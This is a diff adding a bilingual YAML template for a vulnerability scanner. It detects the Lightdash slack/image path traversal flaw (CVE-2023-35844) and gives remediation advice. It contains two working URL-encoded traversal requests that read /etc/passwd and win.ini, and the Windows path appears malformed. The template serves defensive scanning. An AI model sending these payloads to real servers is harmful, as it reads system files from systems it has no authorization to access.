@@ -1,0 +1,67 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-lightdash-slackimg-traversal
+CVEId: "CVE-2023-35844"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/api/v1/slack/image/slack-image%2F..%2F..%2F..%2Fetc%2Fpasswd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "图片代理路径 URL 编码穿越读 /etc/passwd"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/api/v1/slack/image/slack-image%2F..%2F..%2F..C%3A%2FWindows%2Fwin.ini"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "Windows 部署变体读 win.ini"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: "root:"
+    Logic: "or"
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "[fonts]"
+    Logic: "or"
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: []
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "Lightdash slack/image 路径穿越任意文件读取"
+    Description: |
+      Lightdash 数据分析平台 /api/v1/slack/image/ 图片代理接口对下载路径未做归一化（CVE-2023-35844），URL 编码的 %2F..%2F 可穿越至系统任意文件。
+      判定依据：Linux 环境回显 /etc/passwd 的 root: 条目，Windows 环境回显 win.ini 的 [fonts] 段；均为系统文件固定内容，接口正常只返回图片，误报率低。
+    Solution: |
+      升级 Lightdash；对图片代理路径做白名单与归一化处理。
+  en:
+    Name: "Lightdash slack/image Path Traversal File Read"
+    Description: |
+      The /api/v1/slack/image/ proxy of Lightdash fails to normalize download paths (CVE-2023-35844); URL-encoded %2F..%2F chains escape to arbitrary files.
+      Detection: on Linux the response echoes the root: entry of /etc/passwd, on Windows the [fonts] section of win.ini; the endpoint normally returns images only, so false positives are minimal.
+    Solution: |
+      Upgrade Lightdash; whitelist and normalize proxied paths.
